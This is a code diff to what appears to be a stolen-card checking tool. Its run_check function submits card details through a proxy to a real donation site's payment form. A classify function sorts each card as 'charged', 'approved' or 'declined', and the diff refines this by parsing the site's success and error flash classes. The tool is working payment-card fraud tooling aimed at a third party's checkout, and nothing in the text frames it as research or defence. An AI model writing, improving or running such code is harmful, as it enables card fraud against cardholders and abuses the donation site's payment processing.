@@ -145,13 +145,25 @@ def compute_pow_counter(application_id, location_id, session_id, instance_id, po
 
 
 def parse_donate_response(response):
+    """Return (message, code, result) where result is success/error/unknown.
+
+    The site marks the flash box with gc-flash success/error classes; success
+    wording is server-generated so it must not be hardcoded.
+    """
     blocks = re.findall(
-        r'<div\b[^>]*class=["\'][^"\']*\bgc-flash\b[^"\']*["\'][^>]*>(.*?)</div>',
+        r'<div\b[^>]*class=["\']([^"\']*\bgc-flash\b[^"\']*)["\'][^>]*>(.*?)</div>',
         response.text,
         re.IGNORECASE | re.DOTALL,
     )
     messages = []
-    for block in blocks:
+    is_success = False
+    is_error = False
+    for class_attr, block in blocks:
+        classes = class_attr.lower().split()
+        if 'success' in classes:
+            is_success = True
+        if 'error' in classes:
+            is_error = True
         text = html.unescape(re.sub(r'<[^>]+>', '', block))
         text = ' '.join(text.split())
         if text:
@@ -165,7 +177,8 @@ def parse_donate_response(response):
         if code_match:
             code = code_match.group(1)
             break
-    return message, code
+    result = 'success' if is_success else ('error' if is_error else 'unknown')
+    return message, code, result
 
 
 def capture_donate_page(session):
@@ -413,10 +426,11 @@ def run_check(card_str: str, proxy: str | None = None) -> dict:
             'source_id': source_id,
         }
         response = session.post('https://rec-safe.com/donate/', headers=headers, data=data, timeout=45)
-        donate_message, processor_code = parse_donate_response(response)
+        donate_message, processor_code, donate_result = parse_donate_response(response)
         elapsed = round((time.perf_counter() - t0) * 1000)
         return {
             'status': 'ok',
+            'result': donate_result,
             'code': processor_code or '',
             'message': donate_message or '',
             'response': donate_message or response.text[:300],
@@ -450,17 +464,24 @@ def classify(result: dict | None) -> str:
         return 'error'
     msg = str(result.get('message') or result.get('response') or '')
     code = str(result.get('code') or '')
+    flag = str(result.get('result') or '').lower()
     low = f'{code} {msg}'.lower()
     http = int(result.get('http') or 0)
+    # The site's green gc-flash success class is authoritative regardless of
+    # the server-generated wording.
+    if flag == 'success':
+        return 'charged'
     if http >= 500 or http == 0:
         return 'error'
     if any(h in low for h in _LIVE_HINTS):
         return 'approved'
+    if flag == 'error':
+        return 'declined'
     if any(h in low for h in _DECLINE_HINTS):
         return 'declined'
     if any(h in low for h in _SUCCESS_HINTS):
         return 'charged'
-    if http == 200 and msg:
+    if http == 200 and msg and flag != 'unknown':
         return 'approved'
     return 'error' if http >= 400 else 'declined'
 
